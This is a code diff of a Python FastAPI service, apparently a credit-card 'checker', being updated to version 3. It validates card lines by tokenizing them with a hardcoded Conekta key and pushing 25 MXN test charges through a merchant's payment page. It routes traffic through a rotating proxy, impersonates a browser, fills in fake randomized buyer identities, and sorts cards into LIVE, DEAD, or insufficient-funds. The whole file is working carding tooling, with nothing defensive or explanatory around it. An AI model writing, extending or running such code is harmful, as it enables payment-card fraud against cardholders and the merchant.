@@ -1,7 +1,9 @@
-# backend.py - API sincronizada con lattice.js
+# backend.py - API sincronizada con lattice.js (v3)
 # Envuelve check_single del checker botanicoculiacan (Conekta v1)
+# Charged FIJO 25 MXN. Fondos insuficientes se etiqueta en apiConekta.
 # Endpoints: GET /api/health  |  POST /api/check-card
 
+import asyncio
 import base64
 import json
 import os
@@ -24,7 +26,7 @@ import warnings
 warnings.filterwarnings("ignore")
 
 # ============================================================================
-# CONFIGURACIÓN (idéntica al checker original)
+# CONFIGURACIÓN
 # ============================================================================
 
 PROXY_URL = os.getenv(
@@ -41,17 +43,15 @@ TOKEN_URL = "https://api.conekta.io/tokens"
 PUBLIC_KEY = os.getenv("CONEKTA_PUBLIC_KEY", "key_S8CFGKE1szKz8czViNpocsg")
 AUTH_HEADER = "Basic " + base64.b64encode((PUBLIC_KEY + ":").encode()).decode()
 
-MONTO = "25"
+MONTO = "25"                       # CHARGED FIJO — el cliente NO lo puede cambiar
 DESCRIPTION = "Pesos mexicanos"
 IMPERSONATE = "chrome"
 
-# Auth del front (el front envía Bearer + X-Device-Fingerprint)
-API_TOKEN = os.getenv("API_TOKEN", "cyberterroristas-secret-token")  # cámbialo en prod
+API_TOKEN = os.getenv("API_TOKEN", "cyberterroristas-secret-token")
 REQUIRE_AUTH = os.getenv("REQUIRE_AUTH", "1") == "1"
 
 MAX_RETRIES = 8
-MAX_CONCURRENT = int(os.getenv("MAX_CONCURRENT", "4"))  # semáforo global
-THREADS = 15  # no usado en single, pero se conserva por compatibilidad
+MAX_CONCURRENT = int(os.getenv("MAX_CONCURRENT", "4"))
 
 TOKEN_HEADERS = {
     "accept": "application/vnd.conekta-v0.3.0+json",
@@ -65,7 +65,7 @@ PAY_HEADERS = {
 }
 
 # ============================================================================
-# DATOS RANDOMIZADOS DEL DONANTE (idéntico al checker original)
+# DATOS RANDOMIZADOS DEL DONANTE
 # ============================================================================
 
 NOMBRES = ["Juan", "Maria", "Jose", "Guadalupe", "Jesus", "Alejandro", "Fernanda",
@@ -88,14 +88,12 @@ def random_buyer() -> dict:
                "".join(random.choice("0123456789") for _ in range(9))
     correo = f"{nombre.lower().replace(' ', '')}.{primer.lower()}{random.randint(10, 999)}@{random.choice(['gmail.com', 'hotmail.com', 'yahoo.com', 'outlook.com'])}"
     titular = f"{nombre} {apellidos}".upper()
-    return {
-        "nombre": nombre, "apellidos": apellidos, "telefono": telefono,
-        "correo": correo, "titular": titular,
-    }
+    return {"nombre": nombre, "apellidos": apellidos, "telefono": telefono,
+            "correo": correo, "titular": titular}
 
 
 # ============================================================================
-# LÓGICA DE NEGOCIO (idéntica al checker original)
+# LÓGICA DE NEGOCIO (Conekta v1)
 # ============================================================================
 
 def build_session() -> curl_requests.Session:
@@ -147,21 +145,33 @@ def pay(session: curl_requests.Session, buyer: dict, tok: str, number: str) -> T
     return text == "1", text
 
 
-def check_flow(number: str, mm: str, yy: str, cvv: str) -> Tuple[str, str]:
+def _is_insufficient_funds(msg: str) -> bool:
+    """Detecta decline por fondos insuficientes en el texto de pay.php."""
+    if not msg:
+        return False
+    low = msg.lower()
+    return any(k in low for k in (
+        "fondos insuficientes", "insufficient funds", "insufficient_funds",
+        "saldo insuficiente", "no funds", "not enough funds"
+    ))
+
+
+def check_flow(number: str, mm: str, yy: str, cvv: str) -> Tuple[str, str, bool]:
+    """Devuelve (status, message, insufficient_funds)."""
     s = build_session()
     buyer = random_buyer()
     open_pages(s)
     tok, tok_err = tokenize(number, mm, yy, cvv, buyer["titular"])
     if not tok:
-        return "DEATH", tok_err
+        return "DEATH", tok_err, False
     ok, msg = pay(s, buyer, tok, number)
     if ok:
-        return "LIVE", "aprobada por Conekta"
-    return "DEATH", msg or "declinada"
+        return "LIVE", "aprobada por Conekta", False
+    return "DEATH", msg or "declinada", _is_insufficient_funds(msg)
 
 
 # ============================================================================
-# PARSING / VALIDACIÓN (idéntico al checker original)
+# PARSING / VALIDACIÓN
 # ============================================================================
 
 def _luhn_ok(number: str) -> bool:
@@ -204,46 +214,6 @@ def parse_card_line(line: str, now_year: int, now_month: int) -> Tuple[Optional[
     return (card_number, exp_month.zfill(2), exp_year, cvv), ""
 
 
-# ============================================================================
-# CHECK SINGLE (idéntico al checker original, con retry)
-# ============================================================================
-
-def check_single(cc_line: str) -> dict:
-    t0 = time.perf_counter()
-    now = datetime.now()
-    card, parse_error = parse_card_line(cc_line.strip(), now.year, now.month)
-    if card is None:
-        status, message = "DEATH", parse_error or "Invalid card"
-    else:
-        card_number, exp_month, exp_year, cvv = card
-        yy = f"{exp_year % 100:02d}"
-        status, message = "ERROR", "Unknown"
-        for attempt in range(1, MAX_RETRIES + 1):
-            try:
-                status, message = check_flow(card_number, exp_month, yy, cvv)
-            except Exception as e:
-                status, message = "ERROR", f"{type(e).__name__}: {e}"
-            if status in ("LIVE", "DEATH"):
-                break
-            if attempt < MAX_RETRIES:
-                wait = min(90.0, 6.0 + attempt * 5.0) + random.uniform(0, 6)
-                time.sleep(wait)
-
-    if status == "LIVE":
-        api_resp = "Approved 25MXN 🟢"
-    elif status == "DEATH":
-        api_resp = "Declined 25MXN 🔴"
-    else:
-        api_resp = "Error ⚠️"
-
-    return {
-        "card": mask_card(cc_line),
-        "response": message,
-        "apiConekta": api_resp,
-        "timeTaken": f"{time.perf_counter() - t0:.2f}s",
-    }
-
-
 def mask_card(cc_line: str) -> str:
     parts = cc_line.strip().split("|")
     if len(parts) < 4:
@@ -254,20 +224,66 @@ def mask_card(cc_line: str) -> str:
 
 
 # ============================================================================
-# FASTAPI — SINCRONIZACIÓN CON lattice.js
+# CHECK SINGLE (con retry + detección de fondos insuficientes)
 # ============================================================================
 
-app = FastAPI(title="Lattice Checker API", version="2.0.0")
+def check_single(cc_line: str) -> dict:
+    t0 = time.perf_counter()
+    now = datetime.now()
+    card, parse_error = parse_card_line(cc_line.strip(), now.year, now.month)
+
+    insufficient_funds = False
+    if card is None:
+        status, message = "DEATH", parse_error or "Invalid card"
+    else:
+        card_number, exp_month, exp_year, cvv = card
+        yy = f"{exp_year % 100:02d}"
+        status, message = "ERROR", "Unknown"
+        for attempt in range(1, MAX_RETRIES + 1):
+            try:
+                status, message, insufficient_funds = check_flow(card_number, exp_month, yy, cvv)
+            except Exception as e:
+                status, message = "ERROR", f"{type(e).__name__}: {e}"
+                insufficient_funds = False
+            if status in ("LIVE", "DEATH"):
+                break
+            if attempt < MAX_RETRIES:
+                wait = min(90.0, 6.0 + attempt * 5.0) + random.uniform(0, 6)
+                time.sleep(wait)
+
+    if status == "LIVE":
+        api_resp = "Approved 25MXN 🟢"
+    elif status == "DEATH":
+        if insufficient_funds:
+            api_resp = "Declined 25MXN 🔴 (fondos insuficientes)"
+        else:
+            api_resp = "Declined 25MXN 🔴"
+    else:
+        api_resp = "Error ⚠️"
+
+    return {
+        "card": mask_card(cc_line),
+        "response": message,
+        "apiConekta": api_resp,
+        "timeTaken": f"{time.perf_counter() - t0:.2f}s",
+        "insufficient_funds": insufficient_funds,
+    }
+
+
+# ============================================================================
+# FASTAPI
+# ============================================================================
+
+app = FastAPI(title="Lattice Checker API", version="3.0.0")
 
 app.add_middleware(
     CORSMiddleware,
-    allow_origins=["*"],  # en prod restringe a tu dominio
+    allow_origins=["*"],
     allow_credentials=True,
     allow_methods=["*"],
     allow_headers=["*"],
 )
 
-# Semáforo global para no saturar el proxy rotativo
 _sem = threading.Semaphore(MAX_CONCURRENT)
 _lock = threading.Lock()
 _request_count = 0
@@ -275,7 +291,10 @@ _request_count = 0
 
 class CheckCardRequest(BaseModel):
     card: str = Field(..., min_length=12, description="numero|MM|AAAA|CVV")
-    amount: Optional[str] = Field(None, description="informativo; backend usa 25 MXN fijo")
+    amount: Optional[str] = Field(
+        None,
+        description="IGNORADO. El backend usa MONTO='25' fijo. Solo se acepta por compatibilidad."
+    )
 
 
 def _verify_auth(authorization: Optional[str], fingerprint: Optional[str]) -> None:
@@ -286,25 +305,22 @@ def _verify_auth(authorization: Optional[str], fingerprint: Optional[str]) -> No
     token = authorization.split(" ", 1)[1].strip()
     if token != API_TOKEN:
         raise HTTPException(status_code=401, detail="Token inválido")
-    # El front siempre envía fingerprint; no lo validamos contra nada pero lo exigimos
     if not fingerprint:
         raise HTTPException(status_code=400, detail="Falta X-Device-Fingerprint")
 
 
 def _to_front_contract(original: dict, elapsed: float) -> dict:
     """
-    Convierte la salida de check_single al contrato que analizarRespuestaAPI espera:
-      { success, status, message, response: { ...original..., captcha_solved, screenshot } }
-
+    Contrato plano para el front (analizarRespuestaAPI):
+      { success, status, message, apiConekta, timeTaken, raw }
     - status ∈ LIVE | DEAD | 3DS | ERROR
-    - response.apiConekta es la señal principal (Approved/Declined/Error)
-    - response.response = mensaje del decline o "aprobada por Conekta"
-    - response.card, response.timeTaken se preservan para trazabilidad
-    - screenshot = None (este checker no captura)
-    - captcha_solved = None (no hay captcha)
+    - message: string plano (puede contener "fondos insuficientes")
+    - apiConekta: señal principal
+    - raw: objeto original de check_single para trazabilidad
     """
     api = (original.get("apiConekta") or "").lower()
     msg = original.get("response") or ""
+    insufficient = bool(original.get("insufficient_funds"))
 
     if "approved" in api or "🟢" in api:
         status = "LIVE"
@@ -313,23 +329,18 @@ def _to_front_contract(original: dict, elapsed: float) -> dict:
     else:
         status = "ERROR"
 
-    # Detección de 3DS (no ocurre en este flujo, pero lo dejamos por si Conekta cambia)
     if "requires_action" in msg.lower() or "3d secure" in msg.lower() or "3ds" in msg.lower():
         status = "3DS"
 
     return {
         "success": True,
         "status": status,
-        "message": msg,
-        "response": {
-            **original,
-            "captcha_solved": None,
-            "screenshot": None,
-            "elapsed": round(elapsed, 2),
-        },
-        # Campos planos por si el front los quiere leer directo
+        "message": msg,                 # string plano (NO objeto)
         "apiConekta": original.get("apiConekta"),
         "timeTaken": original.get("timeTaken"),
+        "insufficient_funds": insufficient,
+        "raw": original,
+        "elapsed": round(elapsed, 2),
     }
 
 
@@ -338,7 +349,6 @@ async def health(
     authorization: Optional[str] = Header(None),
     x_device_fingerprint: Optional[str] = Header(None, alias="X-Device-Fingerprint"),
 ):
-    # El front llama a /api/health con getAuthHeaders(); validamos igual
     try:
         _verify_auth(authorization, x_device_fingerprint)
     except HTTPException as e:
@@ -347,7 +357,8 @@ async def health(
     return {
         "status": "ok",
         "service": "lattice-checker",
-        "version": "2.0.0",
+        "version": "3.0.0",
+        "charged_fixed_mxn": MONTO,
         "proxy_configured": bool(PROXY_URL),
         "max_concurrent": MAX_CONCURRENT,
         "requests_served": _request_count,
@@ -367,17 +378,20 @@ async def check_card(
     try:
         _verify_auth(authorization, x_device_fingerprint)
     except HTTPException as e:
-        return JSONResponse(status_code=e.status_code, content={"success": False, "status": "ERROR", "message": e.detail})
+        return JSONResponse(status_code=e.status_code,
+                            content={"success": False, "status": "ERROR", "message": e.detail})
 
     card_line = body.card.strip()
     if not card_line:
         raise HTTPException(status_code=400, detail="card vacío")
 
-    # El backend ignora amount (usa MONTO=25 fijo). Lo dejamos pasar para compatibilidad.
+    # CHARGED FIJO: ignoramos cualquier amount del cliente. Solo log si difiere.
+    if body.amount and str(body.amount).strip() != MONTO:
+        print(f"[warn] cliente envió amount={body.amount!r}, ignorado (MONTO fijo={MONTO})")
+
     t0 = time.perf_counter()
 
-    # Semáforo: evita saturar el proxy rotativo si el front se paraleliza en el futuro
-    acquired = _sem.acquire(timeout=300)  # espera hasta 5 min por slot
+    acquired = _sem.acquire(timeout=300)
     if not acquired:
         return JSONResponse(
             status_code=503,
@@ -387,9 +401,6 @@ async def check_card(
     try:
         with _lock:
             _request_count += 1
-        # check_single es bloqueante (requests + sleeps). Lo corremos en threadpool
-        # para no bloquear el event loop de FastAPI.
-        import asyncio
         loop = asyncio.get_event_loop()
         original = await loop.run_in_executor(None, check_single, card_line)
     except Exception as e:
@@ -398,6 +409,7 @@ async def check_card(
             "response": f"{type(e).__name__}: {e}",
             "apiConekta": "Error ⚠️",
             "timeTaken": f"{time.perf_counter() - t0:.2f}s",
+            "insufficient_funds": False,
         }
     finally:
         _sem.release()
